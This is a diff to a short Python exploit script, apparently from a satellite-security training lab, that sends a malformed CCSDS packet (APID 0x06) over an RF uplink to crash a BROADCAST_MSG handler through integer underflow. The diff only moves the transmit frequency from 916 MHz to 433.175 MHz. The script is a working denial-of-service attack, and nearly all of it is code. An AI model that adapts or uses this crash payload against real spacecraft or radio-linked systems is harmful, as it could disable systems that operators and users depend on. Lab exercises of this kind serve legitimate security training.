@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
 Attack 02: BROADCAST_MSG Integer Underflow Crash (RF Variant via Radio 1 RF Uplink)
-Transmits malformed CCSDS APID 0x06 frame over-the-air on 916 MHz.
+Transmits malformed CCSDS APID 0x06 frame over-the-air on 433.175 MHz.
 """
 import os
 import sys
@@ -12,10 +12,10 @@ from pwnsat_packets import build_ccsds_packet
 from pwnsat_rf import FlatSatRF
 
 def main():
-    print("[+] Attack 02: BROADCAST_MSG Integer Underflow Crash (Over-The-Air RF 916 MHz Variant)")
+    print("[+] Attack 02: BROADCAST_MSG Integer Underflow Crash (Over-The-Air RF 433.175 MHz Variant)")
     rf = FlatSatRF()
     packet = build_ccsds_packet(apid=0x06, payload=b"\xFF\x00\xFF\xFF")
-    print("[*] Transmitting crash frame over 916.0 MHz uplink...")
+    print("[*] Transmitting crash frame over 433.175 MHz uplink...")
     rf.transmit_rf(packet)
     print("[✓] RF Crash frame transmitted. NeoPixel LED set to Magenta.")
 
